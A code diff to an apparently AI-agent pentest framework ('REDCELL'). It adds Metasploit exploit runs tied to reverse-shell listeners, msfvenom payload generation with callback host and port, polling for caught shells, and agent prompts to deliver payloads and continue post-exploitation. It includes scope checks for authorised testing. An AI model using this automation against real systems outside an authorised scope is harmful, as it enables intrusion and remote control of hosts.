@@ -4,9 +4,25 @@ compact summary instead of raw text."""
 
 from __future__ import annotations
 
+import asyncio
 from typing import Any
 
+from ...config import settings
+from ...db import session_scope
+from ...repositories import listeners as listeners_repo
+from ...repositories import shells as shells_repo
 from .. import msf, nmap, pivot, webscan
+
+_NO_LISTENER = ("no REDCELL listener is open. Executors cannot open listeners: ask the orchestrator to "
+                "call start_listener with a port first (it returns the callback address), then delegate "
+                "again with that listener_port in the objective and rerun this tool with it.")
+
+
+def _as_int(value: Any) -> int | None:
+    try:
+        return int(value)
+    except (TypeError, ValueError):
+        return None
 
 
 class ToolsetMixin:
@@ -21,6 +37,8 @@ class ToolsetMixin:
             return await self._run_msf_search(args)
         if name == "msf_run":
             return await self._run_msf_run(args)
+        if name == "msf_payload":
+            return await self._run_msf_payload(args)
         if name == "scan_secrets":
             return await self._run_secret_scan(args)
         if name == "osint_subdomains":
@@ -138,8 +156,121 @@ class ToolsetMixin:
             for tok in str(rhosts).replace(",", " ").split():
                 if (blocked := await self._scope_block(tok)):
                     return blocked
-        cmd = msf.build_msf_run(module, {str(k): str(v) for k, v in options.items()})
+        listener_port = _as_int(args.get("listener_port"))
+        use_listener = bool(args.get("use_listener")) or listener_port is not None
+        if not use_listener:
+            cmd = msf.build_msf_run(module, {str(k): str(v) for k, v in options.items()})
+            res = await self._exec(cmd)
+            if self._was_interrupted(res):
+                return {"interrupted": True}
+            return {"ok": True, "output": (getattr(res, "output", "") or "")[-3000:]}
+        target = await self._open_listener_target(listener_port)
+        if target is None:
+            return {"error": _NO_LISTENER}
+        lhost, lport, listener_id, _ = target
+        payload = str(args.get("payload") or "").strip() or msf.default_listener_payload(module)
+        if (bad := msf.reject_run_payload(payload)):
+            return {"error": bad}
+        before = await self._reverse_shell_ids()
+        cmd = msf.build_msf_listener_run(module, {str(k): str(v) for k, v in options.items()},
+                                         payload, lhost, lport)
         res = await self._exec(cmd)
         if self._was_interrupted(res):
             return {"interrupted": True}
-        return {"ok": True, "output": (getattr(res, "output", "") or "")[-3000:]}
+        shell_id = await self._await_new_shell(before)
+        out: dict[str, Any] = {"ok": True, "output": (getattr(res, "output", "") or "")[-3000:],
+                               "listenerId": listener_id, "payload": payload, "lhost": lhost,
+                               "lport": lport, "shellArrived": shell_id is not None}
+        if shell_id is not None:
+            out["shellId"] = shell_id
+            out["note"] = (f"a reverse shell arrived (id {shell_id}); it survives msfconsole exiting. "
+                           "Continue post-exploitation with shell_exec on that shell id.")
+        else:
+            out["note"] = ("the module finished but no shell arrived during the wait; the exploit may not "
+                           "have fired, or the callback is still in flight. Check the Terminals panel or "
+                           "run_facts, and rerun if needed.")
+        return out
+
+    async def _run_msf_payload(self, args: dict[str, Any]) -> dict[str, Any]:
+        payload = str(args.get("payload") or "").strip()
+        if (bad := msf.reject_msfvenom_payload(payload)):
+            return {"error": bad}
+        fmt = str(args.get("format") or args.get("fmt") or "").strip()
+        if not msf.valid_msfvenom_format(fmt):
+            return {"error": "unsupported format; choose one of: " + ", ".join(sorted(msf._MSFVENOM_FORMATS))}
+        encoder = str(args.get("encoder") or "").strip() or None
+        if encoder and not msf.valid_msf_token(encoder):
+            return {"error": "invalid encoder"}
+        arch = str(args.get("arch") or "").strip() or None
+        if arch and not msf.valid_msf_token(arch):
+            return {"error": "invalid arch"}
+        target = await self._open_listener_target(_as_int(args.get("listener_port")))
+        if target is None:
+            return {"error": _NO_LISTENER}
+        lhost, lport, listener_id, bind_port = target
+        name, path = msf.payload_output_path(payload, fmt, bind_port)
+        cmd = msf.build_msfvenom_command(payload, fmt, lhost, lport, path, encoder=encoder, arch=arch)
+        res = await self._exec(cmd)
+        if self._was_interrupted(res):
+            return {"interrupted": True}
+        sha, size = msf.parse_msfvenom_meta(getattr(res, "output", "") or "")
+        if sha is None and size is None:
+            tail = (getattr(res, "output", "") or "")[-500:]
+            return {"error": f"msfvenom did not produce the payload. Output tail: {tail}"}
+        return {"ok": True, "path": path, "name": name, "size": size, "sha256": sha,
+                "payload": payload, "format": fmt, "lhost": lhost, "lport": lport,
+                "listenerId": listener_id,
+                "note": (f"payload written to {path} in the Kali container, wired to the open listener. "
+                         "Deliver it to the target so it calls back; the caught shell then shows in the "
+                         "Terminals panel for shell_exec.")}
+
+    async def _open_listener_target(self, listener_port: int | None):
+        """Resolve an open REDCELL listener to (lhost, lport, listener_id, bind_port), or None."""
+        async with session_scope() as s:
+            listeners = await listeners_repo.list_for_session(s, self.session_id, status="listening")
+        if not listeners:
+            return None
+        chosen = None
+        if listener_port is not None:
+            for ls in listeners:
+                if ls.bind.rpartition(":")[2] == str(listener_port):
+                    chosen = ls
+                    break
+            if chosen is None:
+                return None
+        else:
+            chosen = listeners[0]
+        bind_port = _as_int(chosen.bind.rpartition(":")[2])
+        if bind_port is None:
+            return None
+        lhost, lport = self._listener_lhost_lport(bind_port)
+        return lhost, lport, chosen.id, bind_port
+
+    def _listener_lhost_lport(self, port: int) -> tuple[str, str]:
+        """The callback host and port a payload must dial: the address start_listener published
+        for this port when known, else derived from the backend (remote host or callback host)."""
+        entry = self._listener_callbacks.get(port)
+        if entry and entry.get("callback"):
+            host, _, cport = str(entry["callback"]).rpartition(":")
+            if host:
+                return host, (cport or str(port))
+        remote = self.server is not None and getattr(self.backend, "kind", "") == "remote-docker"
+        host = self.server.host if remote else settings.callback_host
+        return host, str(port)
+
+    async def _reverse_shell_ids(self) -> set[str]:
+        async with session_scope() as s:
+            shells = await shells_repo.list_for_session(s, self.session_id, kind="reverse", status="running")
+        return {sh.id for sh in shells}
+
+    async def _await_new_shell(self, before: set[str], timeout: float = 10.0,
+                               interval: float = 0.5) -> str | None:
+        loop = asyncio.get_event_loop()
+        deadline = loop.time() + timeout
+        while True:
+            new = await self._reverse_shell_ids() - before
+            if new:
+                return sorted(new)[0]
+            if loop.time() >= deadline:
+                return None
+            await asyncio.sleep(interval)
